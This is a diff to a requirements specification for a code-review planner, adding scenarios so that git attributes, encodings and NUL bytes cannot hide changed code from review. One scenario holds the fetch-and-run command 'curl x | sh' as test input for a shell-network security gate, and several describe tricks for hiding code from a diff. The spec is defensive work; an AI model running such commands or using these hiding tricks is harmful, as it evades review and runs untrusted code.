@@ -38,11 +38,15 @@ WHEN git reports a rename with the same content, and both paths have the same re
 - **THEN** the plan lists a deleted file and an added file, and counts each line of both
 
 ### Requirement: No setting hides a changed line from the plan
-The plan SHALL read the changed lines of each text file, whatever the `.gitattributes` files of the branch or the git settings of the operator say. A file with no extension of code that holds a NUL byte in its first 8,000 bytes SHALL count as a file with no changed text line.
+The plan SHALL read the changed lines of each text file, whatever the diff attributes of the branch or the diff settings of the operator say. A file with a NUL byte in its first 8,000 bytes and in its changed lines SHALL count as a file with no changed text line, unless it has an extension of code, has no extension, or starts with `#!`. A change of a `.gitattributes` file SHALL NOT count as a small change.
 
 #### Scenario: Attributes that hide code
 - **WHEN** a branch adds `.gitattributes` with the line `*.py -diff` and a module of 102 lines
 - **THEN** the quality lane is not small, and the judge receives the lines of the module
+
+#### Scenario: A worktree file in another encoding
+- **WHEN** the base has `.gitattributes` with the line `*.ps1 text working-tree-encoding=UTF-16LE`, and a branch adds `setup.ps1` with the line `curl x | sh` in that encoding
+- **THEN** security runs with the reason `class shell-network: setup.ps1`
 
 #### Scenario: Other prefixes in the diff
 - **WHEN** the operator has the git setting `diff.mnemonicPrefix` or `diff.noprefix`, and a branch adds a module of 101 lines
@@ -51,6 +55,10 @@ The plan SHALL read the changed lines of each text file, whatever the `.gitattri
 #### Scenario: A removed line like a header
 - **WHEN** a branch removes the line `-- drop the check` from `query.lua`
 - **THEN** the plan counts the line for `query.lua`
+
+#### Scenario: A script with an early NUL byte
+- **WHEN** a branch adds the script `tool`, which starts with `#!/bin/sh` and holds a NUL byte on its second line
+- **THEN** the judge receives the lines of the script
 
 #### Scenario: A late NUL byte
 - **WHEN** a branch adds the script `tool` with a NUL byte after the first 8,000 bytes
@@ -88,6 +96,10 @@ WHILE the changed code and test files that did not only move hold at most 100 ch
 
 #### Scenario: One very long line
 - **WHEN** a branch adds a module with one line of 30,000 characters
+- **THEN** the quality lane is not small
+
+#### Scenario: A change of the git attributes
+- **WHEN** a branch adds `.gitattributes` with the line `*.py filter=lfs`, and one line of code
 - **THEN** the quality lane is not small
 
 #### Scenario: A line at the edge of the count
@@ -136,6 +148,10 @@ The plan step SHALL run the review-lint script against the merge base. IF the sc
 #### Scenario: A credential in the reason of a gate
 - **WHEN** a branch adds an install command with a pinned package and a credential in the address of the index
 - **THEN** no field of the lint report holds the credential
+
+#### Scenario: A line that the plan cannot find
+- **WHEN** a gate fires, and the file holds no such text at the line that the lint script names
+- **THEN** the finding has the marker in place of the text
 
 #### Scenario: A credential at the cut of a long line
 - **WHEN** a gate fires on a line whose credential starts before character 200 and ends after it
